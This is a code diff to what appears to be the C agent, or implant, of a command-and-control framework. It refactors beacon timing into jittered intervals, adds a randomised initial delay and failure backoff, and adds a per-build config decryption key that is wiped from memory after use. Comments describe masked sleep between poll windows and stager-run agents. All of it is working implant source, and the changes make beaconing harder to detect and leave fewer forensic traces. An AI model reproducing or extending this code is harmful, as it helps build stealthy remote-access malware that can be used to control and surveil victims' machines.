@@ -11,9 +11,10 @@
  * tunnel and masks the idle periods between poll windows. This is the binary
  * the e2e test drives against the real C2.
  *
- * The encrypted CBOR config and the build-wide magic string are rendered at
- * build time by the Go C2 (lib/cagent, compiled via the Makefile's CONFIG_SRC)
- * and linked as ordinary data; embedded_config.h declares the symbols.
+ * The encrypted CBOR config, its per-build key, and the build-wide magic
+ * string are rendered at build time by the Go C2 (lib/cagent, compiled via
+ * the Makefile's CONFIG_SRC) and linked as ordinary data;
+ * embedded_config.h declares the symbols.
  */
 
 #define _POSIX_C_SOURCE 200809L
@@ -44,6 +45,7 @@
 #if C2_AGENT_ENABLE_RVVM
 #include "rvvm.h"
 #endif
+#include "beacon_timing.h"
 #include "embedded_config.h"
 #include "gzip.h"
 #include "memfile.h"
@@ -78,6 +80,8 @@ __attribute__((weak)) const uint8_t c2_embedded_config[] = {0};
 __attribute__((weak)) const size_t c2_embedded_config_len = 0;
 __attribute__((weak)) const uint8_t c2_magic_string[] = {0};
 __attribute__((weak)) const size_t c2_magic_string_len = 0;
+__attribute__((weak)) const uint8_t c2_config_key[] = {0};
+__attribute__((weak)) const size_t c2_config_key_len = 0;
 __attribute__((weak)) const char c2_build_version[] = "N/A";
 
 /* ------------------------------------------------------------------------- */
@@ -154,40 +158,47 @@ static void agent_sleep(const c2_agent_config *cfg, unsigned secs) {
 
 /* The C agent masks the idle gap between poll windows. The default profile is
  * 30-60s of masked sleep, matching the shipped C agent config. */
-#define C2_DEFAULT_POLL_INTERVAL 60
 #define C2_DEFAULT_POLL_WINDOW 5
-#define C2_DEFAULT_JITTER_PERCENT 50
-#define C2_MAX_POLL_INTERVAL 86400
 
 static unsigned c2_poll_interval_seconds(const c2_agent_config *cfg) {
-  int32_t interval = cfg != NULL ? cfg->poll_interval : 0;
-  if (interval <= 0)
-    interval = C2_DEFAULT_POLL_INTERVAL;
-  if (interval > C2_MAX_POLL_INTERVAL)
-    interval = C2_MAX_POLL_INTERVAL;
-  return (unsigned)interval;
+  return c2_bt_interval(cfg != NULL ? cfg->poll_interval : 0);
 }
 
-/* Mirror the Go HTTP-poll jitter: sleep in [interval*(1-jitter%), interval]. */
-static unsigned c2_poll_sleep_seconds(const c2_crypto_backend *be,
-                                      const c2_agent_config *cfg) {
-  unsigned interval = c2_poll_interval_seconds(cfg);
-  int32_t jitter = cfg != NULL ? cfg->jitter : 0;
-  if (jitter <= 0)
-    jitter = C2_DEFAULT_JITTER_PERCENT;
-  if (jitter > 100)
-    jitter = 100;
+static int32_t poll_jitter_percent(const c2_agent_config *cfg) {
+  return c2_bt_jitter(cfg != NULL ? cfg->jitter : 0);
+}
 
-  uint32_t span = (uint32_t)(((uint64_t)interval * (uint32_t)jitter) / 100u);
-  if (span == 0)
-    return interval;
-
+static uint32_t poll_random_u32(const c2_crypto_backend *be) {
   uint32_t r = 0;
   if (be == NULL || be->random == NULL ||
       be->random(be->ctx, (uint8_t *)&r, sizeof r) != 0)
     r = (uint32_t)time(NULL);
-  unsigned secs = interval - (r % (span + 1));
-  return secs == 0 ? 1 : secs;
+  return r;
+}
+
+static unsigned c2_jittered_sleep(const c2_crypto_backend *be,
+                                  const c2_agent_config *cfg,
+                                  unsigned interval) {
+  return c2_bt_jittered(interval, poll_jitter_percent(cfg),
+                        poll_random_u32(be));
+}
+
+static unsigned c2_poll_sleep_seconds(const c2_crypto_backend *be,
+                                      const c2_agent_config *cfg) {
+  return c2_jittered_sleep(be, cfg, c2_poll_interval_seconds(cfg));
+}
+
+static unsigned c2_initial_delay_seconds(const c2_crypto_backend *be,
+                                         const c2_agent_config *cfg) {
+  return c2_bt_initial(c2_poll_interval_seconds(cfg), poll_jitter_percent(cfg),
+                       poll_random_u32(be));
+}
+
+static unsigned c2_backoff_sleep_seconds(const c2_crypto_backend *be,
+                                         const c2_agent_config *cfg,
+                                         unsigned failures) {
+  return c2_bt_backoff(c2_poll_interval_seconds(cfg), failures,
+                       poll_jitter_percent(cfg), poll_random_u32(be));
 }
 
 static int cmd_eq(c2_str a, const char *b) {
@@ -791,16 +802,22 @@ static int agent_run(void) {
 
   uint8_t plain[16384];
   size_t plain_len = 0;
-  c2_str magic = c2_str_of((const char *)c2_magic_string, c2_magic_string_len);
-  c2_status st =
-      c2_config_decrypt(be, magic, c2_embedded_config, c2_embedded_config_len,
-                        plain, sizeof(plain), &plain_len);
+  c2_str config_key = c2_str_of((const char *)c2_config_key, c2_config_key_len);
+  if (config_key.len == 0) {
+    TRACE("[agent] no config key\n");
+    return 1;
+  }
+  c2_status st = c2_config_decrypt(be, config_key, c2_embedded_config,
+                                   c2_embedded_config_len, plain, sizeof(plain),
+                                   &plain_len);
   if (st != C2_OK) {
     TRACE("[agent] config decrypt failed: %d\n", st);
     return 1;
   }
   TRACE("[agent] config decrypted: %zu bytes\n", plain_len);
+  c2_platform_wipe_rodata((void *)c2_config_key, c2_config_key_len);
   c2_platform_wipe_rodata((void *)c2_embedded_config, c2_embedded_config_len);
+  c2_str magic = c2_str_of((const char *)c2_magic_string, c2_magic_string_len);
 
   c2_agent_config cfg;
   memset(&cfg, 0, sizeof(cfg));
@@ -874,7 +891,15 @@ static int agent_run(void) {
    * by the C2's 35-70s HTTP long-poll. Commands issued while it sleeps are
    * queued by the C2 and delivered by the next hello. */
   int need_checkin = 1;
+  unsigned failures = 0;
   g_need_checkin = &need_checkin;
+  unsigned initial_delay = c2_initial_delay_seconds(be, &cfg);
+  if (initial_delay > 0) {
+    TRACE("[agent] initial delay: %us\n", initial_delay);
+    /* Not agent_sleep: a stager-run agent must not take the no-mask exit path
+     * before it has ever checked in. */
+    c2_platform_sleep_ms(initial_delay * 1000u);
+  }
   for (;;) {
     if (need_checkin) {
       /* Every agent decides its own removal deadline. The C2 never probes it
@@ -893,11 +918,13 @@ static int agent_run(void) {
       }
       if ((st = c2_session_checkin(&s, &info)) != C2_OK) {
         TRACE("[agent] checkin failed: %d\n", st);
-        agent_sleep(&cfg, c2_poll_sleep_seconds(be, &cfg));
+        failures++;
+        agent_sleep(&cfg, c2_backoff_sleep_seconds(be, &cfg, failures));
         continue;
       }
       TRACE("[agent] checkin ok\n");
       need_checkin = 0;
+      failures = 0;
     }
 
     c2_secureconn msg;
@@ -905,14 +932,16 @@ static int agent_run(void) {
                                     &msg)) != C2_OK) {
       TRACE("[agent] msg route open failed: %d\n", st);
       need_checkin = 1;
-      agent_sleep(&cfg, c2_poll_sleep_seconds(be, &cfg));
+      failures++;
+      agent_sleep(&cfg, c2_backoff_sleep_seconds(be, &cfg, failures));
       continue;
     }
     if ((st = c2_session_hello(&s, &msg, 1)) != C2_OK) {
       TRACE("[agent] hello failed: %d\n", st);
       c2_secureconn_close(&msg);
       need_checkin = 1;
-      agent_sleep(&cfg, c2_poll_sleep_seconds(be, &cfg));
+      failures++;
+      agent_sleep(&cfg, c2_backoff_sleep_seconds(be, &cfg, failures));
       continue;
     }
     TRACE("[agent] hello sent\n");
@@ -925,6 +954,7 @@ static int agent_run(void) {
       if ((st = c2_session_read(&s, &msg, &m, &is_job)) != C2_OK) {
         if (st == C2_ERR_TIMEOUT) {
           TRACE("[agent] idle poll window elapsed, sleeping\n");
+          failures = 0;
           break;
         }
         TRACE("[agent] read failed: %d\n", st);
@@ -943,10 +973,16 @@ static int agent_run(void) {
     }
 
     c2_secureconn_close(&msg);
-    if (tunnel_failed)
+    unsigned sleep_secs;
+    if (tunnel_failed) {
       need_checkin = 1;
+      failures++;
+      sleep_secs = c2_backoff_sleep_seconds(be, &cfg, failures);
+    } else {
+      sleep_secs = c2_poll_sleep_seconds(be, &cfg);
+    }
     TRACE("[agent] masked sleep\n");
-    agent_sleep(&cfg, c2_poll_sleep_seconds(be, &cfg));
+    agent_sleep(&cfg, sleep_secs);
   }
 }
 
